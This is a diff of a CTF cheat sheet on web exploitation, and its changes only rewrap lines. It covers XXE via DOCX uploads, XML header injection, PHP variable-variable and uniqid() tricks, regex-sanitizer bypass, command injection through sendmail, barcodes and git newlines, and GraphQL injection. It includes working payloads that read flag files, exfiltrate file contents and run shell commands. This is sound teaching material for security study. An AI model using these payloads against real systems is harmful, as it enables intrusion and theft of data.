@@ -1,26 +1,39 @@
 # CTF Web - XXE, XML Injection, Command Injection, GraphQL
 
-XXE payloads, XML injection, PHP variable-variable tricks, sequential regex bypasses, command injection, and GraphQL exploitation. For core server-side injection (PHP type juggling, file inclusion, SSTI, SSRF), see [server-side.md](server-side.md).
+XXE payloads, XML injection, PHP variable-variable tricks, sequential regex
+bypasses, command injection, and GraphQL exploitation. For core server-side
+injection (PHP type juggling, file inclusion, SSTI, SSRF), see
+[server-side.md](server-side.md).
 
 ## Table of Contents
 
 - [XXE (XML External Entity)](#xxe-xml-external-entity)
   - [Basic XXE](#basic-xxe)
   - [OOB XXE with External DTD](#oob-xxe-with-external-dtd)
-  - [XXE via DOCX/Office XML Upload (School CTF 2016)](#xxe-via-docxoffice-xml-upload-school-ctf-2016)
-- [XML Injection via X-Forwarded-For Header (Pwn2Win 2016)](#xml-injection-via-x-forwarded-for-header-pwn2win-2016)
-- [PHP Variable Variables ($$var) Abuse (bugs_bunny 2017)](#php-variable-variables-var-abuse-bugs_bunny-2017)
-- [PHP uniqid() Predictable Filename (EKOPARTY 2017)](#php-uniqid-predictable-filename-ekoparty-2017)
-- [Sequential Regex Replacement Bypass (Tokyo Westerns 2017)](#sequential-regex-replacement-bypass-tokyo-westerns-2017)
+  - [XXE via DOCX/Office XML Upload (School CTF
+    2016)](#xxe-via-docxoffice-xml-upload-school-ctf-2016)
+- [XML Injection via X-Forwarded-For Header (Pwn2Win
+  2016)](#xml-injection-via-x-forwarded-for-header-pwn2win-2016)
+- [PHP Variable Variables ($$var) Abuse (bugs_bunny
+  2017)](#php-variable-variables-var-abuse-bugs_bunny-2017)
+- [PHP uniqid() Predictable Filename (EKOPARTY
+  2017)](#php-uniqid-predictable-filename-ekoparty-2017)
+- [Sequential Regex Replacement Bypass (Tokyo Westerns
+  2017)](#sequential-regex-replacement-bypass-tokyo-westerns-2017)
 - [Command Injection](#command-injection)
   - [Newline Bypass](#newline-bypass)
   - [Incomplete Blocklist Bypass](#incomplete-blocklist-bypass)
-  - [Sendmail Parameter Injection via CGI (SECCON 2015)](#sendmail-parameter-injection-via-cgi-seccon-2015)
-  - [Multi-Barcode Concatenation to Shell Injection (BSidesSF 2024)](#multi-barcode-concatenation-to-shell-injection-bsidessf-2024)
-  - [Git CLI Newline Injection via URL Path (BSidesSF 2026)](#git-cli-newline-injection-via-url-path-bsidessf-2026)
-- [GraphQL Injection and Exploitation (Hack.lu CTF 2020, HeroCTF v5)](#graphql-injection-and-exploitation-hacklu-ctf-2020-heroctf-v5)
+  - [Sendmail Parameter Injection via CGI (SECCON
+    2015)](#sendmail-parameter-injection-via-cgi-seccon-2015)
+  - [Multi-Barcode Concatenation to Shell Injection (BSidesSF
+    2024)](#multi-barcode-concatenation-to-shell-injection-bsidessf-2024)
+  - [Git CLI Newline Injection via URL Path (BSidesSF
+    2026)](#git-cli-newline-injection-via-url-path-bsidessf-2026)
+- [GraphQL Injection and Exploitation (Hack.lu CTF 2020, HeroCTF
+  v5)](#graphql-injection-and-exploitation-hacklu-ctf-2020-heroctf-v5)
   - [Introspection and Schema Discovery](#introspection-and-schema-discovery)
-  - [Query Batching and Aliasing for Rate Limit Bypass](#query-batching-and-aliasing-for-rate-limit-bypass)
+  - [Query Batching and Aliasing for Rate Limit
+    Bypass](#query-batching-and-aliasing-for-rate-limit-bypass)
   - [String Interpolation Injection](#string-interpolation-injection)
 
 ---
@@ -47,7 +60,9 @@ Host evil.dtd:
 
 ### XXE via DOCX/Office XML Upload (School CTF 2016)
 
-DOCX files are ZIP archives containing XML. Modify `[Content_Types].xml` inside the DOCX to inject XXE payloads that execute when the server parses the uploaded document.
+DOCX files are ZIP archives containing XML. Modify `[Content_Types].xml` inside
+the DOCX to inject XXE payloads that execute when the server parses the uploaded
+document.
 
 ```bash
 # Step 1: Create a minimal DOCX and extract it
@@ -76,27 +91,40 @@ curl -F "file=@exploit.docx" http://target/upload
 # Response or error message may contain base64-encoded file contents
 ```
 
-**Key insight:** Any file format based on ZIP+XML (DOCX, XLSX, PPTX, ODT, SVG+ZIP) can carry XXE payloads. The parser often processes `[Content_Types].xml` first, making it the ideal injection point. Use `php://filter/convert.base64-encode` for binary-safe exfiltration.
+**Key insight:** Any file format based on ZIP+XML (DOCX, XLSX, PPTX, ODT,
+SVG+ZIP) can carry XXE payloads. The parser often processes
+`[Content_Types].xml` first, making it the ideal injection point. Use
+`php://filter/convert.base64-encode` for binary-safe exfiltration.
 
 ---
 
 ## XML Injection via X-Forwarded-For Header (Pwn2Win 2016)
 
-Application builds XML from HTTP headers (e.g., `X-Forwarded-For`) without sanitization. First-tag-wins XML parsing allows injecting arbitrary elements:
+Application builds XML from HTTP headers (e.g., `X-Forwarded-For`) without
+sanitization. First-tag-wins XML parsing allows injecting arbitrary elements:
 
 ```http
 X-Forwarded-For: 1.2.3.4</ip><admin>true</admin><ip>4.3.2.1
 ```
 
-Produces: `<session><ip>1.2.3.4</ip><admin>true</admin><ip>4.3.2.1</ip><admin>false</admin></session>` -- the XML parser takes the first `<admin>true</admin>`, ignoring the legitimate `<admin>false</admin>` that follows.
+Produces:
+`<session><ip>1.2.3.4</ip><admin>true</admin><ip>4.3.2.1</ip><admin>false</admin></session>`
+-- the XML parser takes the first `<admin>true</admin>`, ignoring the legitimate
+`<admin>false</admin>` that follows.
 
-**Key insight:** XML injection via HTTP headers when server builds XML from header values without escaping. First-match semantics exploit duplicate tags. Check any header that appears in server responses or logs as structured data (`X-Forwarded-For`, `User-Agent`, `Referer`).
+**Key insight:** XML injection via HTTP headers when server builds XML from
+header values without escaping. First-match semantics exploit duplicate tags.
+Check any header that appears in server responses or logs as structured data
+(`X-Forwarded-For`, `User-Agent`, `Referer`).
 
 ---
 
 ## PHP Variable Variables ($$var) Abuse (bugs_bunny 2017)
 
-**Pattern:** PHP's variable variables (`$$key`) allow using a variable's value as the name of another variable. When a loop iterates over GET/POST parameters and assigns them as `$$key = $$value`, supplying `?_200=flag` captures `$flag`'s value into `$_200` before it gets overwritten.
+**Pattern:** PHP's variable variables (`$$key`) allow using a variable's value
+as the name of another variable. When a loop iterates over GET/POST parameters
+and assigns them as `$$key = $$value`, supplying `?_200=flag` captures `$flag`'s
+value into `$_200` before it gets overwritten.
 
 ```php
 // Vulnerable pattern: loop that processes GET parameters as variable aliases
@@ -112,15 +140,22 @@ curl "http://target/page.php?_200=flag"
 # PHP executes: $_200 = $flag → flag is now in $_200 which gets echoed
 ```
 
-**How to find the output variable:** Look for variables beginning with HTTP status codes (e.g., `$_200`, `$_404`) in the source, or any variable echoed to output that starts with an underscore.
+**How to find the output variable:** Look for variables beginning with HTTP
+status codes (e.g., `$_200`, `$_404`) in the source, or any variable echoed to
+output that starts with an underscore.
 
-**Key insight:** `$$key` creates arbitrary variable aliases; iterating GET/POST params with `$$key = $$value` lets an attacker redirect protected variables (like `$flag`) into any output variable they control by naming the output variable as the key and the secret variable as the value.
+**Key insight:** `$$key` creates arbitrary variable aliases; iterating GET/POST
+params with `$$key = $$value` lets an attacker redirect protected variables
+(like `$flag`) into any output variable they control by naming the output
+variable as the key and the secret variable as the value.
 
 ---
 
 ## PHP uniqid() Predictable Filename (EKOPARTY 2017)
 
-**Pattern:** PHP's `uniqid()` uses `gettimeofday()` internally. The first 8 hex characters encode the Unix timestamp in seconds, making filenames predictable within a bounded time window.
+**Pattern:** PHP's `uniqid()` uses `gettimeofday()` internally. The first 8 hex
+characters encode the Unix timestamp in seconds, making filenames predictable
+within a bounded time window.
 
 ```php
 // Vulnerable: uses uniqid() to name an uploaded/generated file
@@ -146,15 +181,22 @@ for ts in range(start_ts, end_ts):
         break
 ```
 
-**Narrowing the window:** The server's `Date` response header tells you the server's current time. Record it when triggering file creation; the timestamp in the filename will match that second.
+**Narrowing the window:** The server's `Date` response header tells you the
+server's current time. Record it when triggering file creation; the timestamp in
+the filename will match that second.
 
-**Key insight:** PHP `uniqid()` first 8 hex chars = Unix timestamp in seconds. The file is fully predictable within a known time window — brute-force is O(seconds in window), typically under 100 requests.
+**Key insight:** PHP `uniqid()` first 8 hex chars = Unix timestamp in seconds.
+The file is fully predictable within a known time window — brute-force is
+O(seconds in window), typically under 100 requests.
 
 ---
 
 ## Sequential Regex Replacement Bypass (Tokyo Westerns 2017)
 
-**Pattern:** When a sanitizer applies regex replacements sequentially (not simultaneously), the first replacement can produce a substring that the second replacement should catch — but since the second replacement already ran (or the first runs after the second), the dangerous pattern survives.
+**Pattern:** When a sanitizer applies regex replacements sequentially (not
+simultaneously), the first replacement can produce a substring that the second
+replacement should catch — but since the second replacement already ran (or the
+first runs after the second), the dangerous pattern survives.
 
 ```php
 // Vulnerable: replacements run in sequence on the same string
@@ -178,7 +220,11 @@ curl "http://target/" --data 'input=<img sron=c onerror=alert(1)>'
 # <scr\x00ipt>, <scr ipt>, embed keyword inside itself
 ```
 
-**Key insight:** Sequential regex replacements let pass N reconstruct what pass M already checked. The first replacement produces a pattern the second was designed to catch, but because the second has already run (or the first runs last), the reconstructed dangerous pattern passes through. Always apply sanitization in a single idempotent pass or use a parser-based sanitizer.
+**Key insight:** Sequential regex replacements let pass N reconstruct what pass
+M already checked. The first replacement produces a pattern the second was
+designed to catch, but because the second has already run (or the first runs
+last), the reconstructed dangerous pattern passes through. Always apply
+sanitization in a single idempotent pass or use a parser-based sanitizer.
 
 ---
 
@@ -212,21 +258,29 @@ mail=' -bp|ls SECRETS #
 mail=' -bp|cat SECRETS/backdoor123.php #
 ```
 
-The `-bp` flag forces sendmail into queue-print mode (non-interactive), and `|` pipes to shell. Discovery chain: find `.cgi_bak` backup files to read source → identify injection point → execute commands.
+The `-bp` flag forces sendmail into queue-print mode (non-interactive), and `|`
+pipes to shell. Discovery chain: find `.cgi_bak` backup files to read source →
+identify injection point → execute commands.
 
 ### Multi-Barcode Concatenation to Shell Injection (BSidesSF 2024)
 
-When a service processes images containing barcodes (via zbar/zxing), multiple barcodes in one image get concatenated into a single string. Exploit by combining a valid barcode with a malicious Code128 barcode:
+When a service processes images containing barcodes (via zbar/zxing), multiple
+barcodes in one image get concatenated into a single string. Exploit by
+combining a valid barcode with a malicious Code128 barcode:
 
-1. **Create valid barcode:** Generate UPC/EAN-13 barcode that passes type validation
-2. **Create injection barcode:** Generate Code128 barcode containing shell metacharacters:
+1. **Create valid barcode:** Generate UPC/EAN-13 barcode that passes type
+   validation
+2. **Create injection barcode:** Generate Code128 barcode containing shell
+   metacharacters:
 
    ```text
    test", "node": "hi'; cat /flag > /tmp/out; #
    ```
 
-3. **Combine into single image:** `montage valid.png malicious.png -tile 2x1 combined.png`
-4. **Upload:** Scanner reads both barcodes, concatenates values, and passes to a system() call or JSON parser
+3. **Combine into single image:** `montage valid.png malicious.png -tile 2x1
+   combined.png`
+4. **Upload:** Scanner reads both barcodes, concatenates values, and passes to a
+   system() call or JSON parser
 
 ```bash
 # Generate Code128 barcode with injection payload
@@ -240,11 +294,18 @@ code.save('inject')
 montage valid_upc.png inject.png -tile 2x1 -geometry +0+0 payload.png
 ```
 
-**Key insight:** Barcode libraries process ALL detected barcodes in an image. Type validation (e.g., "must be UPC") may only check the first barcode, while concatenated output from all barcodes flows into downstream processing. This is analogous to HTTP parameter pollution but for visual data.
+**Key insight:** Barcode libraries process ALL detected barcodes in an image.
+Type validation (e.g., "must be UPC") may only check the first barcode, while
+concatenated output from all barcodes flows into downstream processing. This is
+analogous to HTTP parameter pollution but for visual data.
 
 ### Git CLI Newline Injection via URL Path (BSidesSF 2026)
 
-**Pattern (gitfab):** A web-based repository viewer shells out to git CLI using backticks: `` `git show "#{path}"` ``. The application sanitizes shell metacharacters (`<`, `>`, `|`, `;`, `&`) but allows newlines. URL-encoded newline (`%0a`) in the path parameter breaks out of the git command and injects arbitrary shell commands.
+**Pattern (gitfab):** A web-based repository viewer shells out to git CLI using
+backticks: `` `git show "#{path}"` ``. The application sanitizes shell
+metacharacters (`<`, `>`, `|`, `;`, `&`) but allows newlines. URL-encoded
+newline (`%0a`) in the path parameter breaks out of the git command and injects
+arbitrary shell commands.
 
 ```text
 GET /file/test%22%0acat%20/home/ctf/flag.txt%0aecho%20%22 HTTP/1.1
@@ -267,11 +328,19 @@ response = HTTParty.get("http://target/file/#{URI.encode_www_form_component(path
 puts response.body
 ```
 
-**Key insight:** Newline (`\n`, `%0a`) is frequently overlooked in command injection filters. While `;`, `|`, and `&` are commonly blocked, newline acts as a command separator in shell and is valid in URLs. Any application that passes URL path components to shell commands via string interpolation (backticks, `system()`, `popen()`) is vulnerable if newlines aren't filtered.
+**Key insight:** Newline (`\n`, `%0a`) is frequently overlooked in command
+injection filters. While `;`, `|`, and `&` are commonly blocked, newline acts as
+a command separator in shell and is valid in URLs. Any application that passes
+URL path components to shell commands via string interpolation (backticks,
+`system()`, `popen()`) is vulnerable if newlines aren't filtered.
 
-**When to recognize:** Web app interacts with git, svn, or other CLI tools. Source shows shell interpolation with partial sanitization. Test with `%0a` (newline) and `%0d%0a` (CRLF) in URL parameters.
+**When to recognize:** Web app interacts with git, svn, or other CLI tools.
+Source shows shell interpolation with partial sanitization. Test with `%0a`
+(newline) and `%0d%0a` (CRLF) in URL parameters.
 
-**Defense check:** Does the filter block `\n` (0x0a)? Does it use allowlists instead of blocklists? Does it use `execve()` (no shell) instead of `system()` (shell)?
+**Defense check:** Does the filter block `\n` (0x0a)? Does it use allowlists
+instead of blocklists? Does it use `execve()` (no shell) instead of `system()`
+(shell)?
 
 ---
 
@@ -320,8 +389,17 @@ const query = `mutation { doAction(input: "${userInput}") { result } }`;
 // mutation { doAction(input: "") { result } } mutation { adminAction(secret: true) { flag } } #") { result } }
 ```
 
-**Key insight:** GraphQL combines query language power with REST-like endpoints. Three main attack surfaces: (1) introspection reveals the full API schema, (2) query batching/aliasing bypasses rate limits and multiplies actions, (3) string interpolation in server-side query construction enables injection similar to SQLi.
+**Key insight:** GraphQL combines query language power with REST-like endpoints.
+Three main attack surfaces: (1) introspection reveals the full API schema, (2)
+query batching/aliasing bypasses rate limits and multiplies actions, (3) string
+interpolation in server-side query construction enables injection similar to
+SQLi.
 
 ---
 
-*See also: [server-side-exec.md](server-side-exec.md) for code execution attacks (Ruby/Perl/JS/LaTeX/Prolog injection, PHP preg_replace /e, ReDoS, file upload to RCE, PHP deserialization, XPath injection, Thymeleaf SpEL SSTI), and [server-side-exec-2.md](server-side-exec-2.md) for SQLi keyword fragmentation, SQL WHERE bypass, SQL via DNS, bash brace expansion, Common Lisp injection, PHP7 OPcache, PNG/PHP polyglot upload, and more.*
+*See also: [server-side-exec.md](server-side-exec.md) for code execution attacks
+(Ruby/Perl/JS/LaTeX/Prolog injection, PHP preg_replace /e, ReDoS, file upload to
+RCE, PHP deserialization, XPath injection, Thymeleaf SpEL SSTI), and
+[server-side-exec-2.md](server-side-exec-2.md) for SQLi keyword fragmentation,
+SQL WHERE bypass, SQL via DNS, bash brace expansion, Common Lisp injection, PHP7
+OPcache, PNG/PHP polyglot upload, and more.*
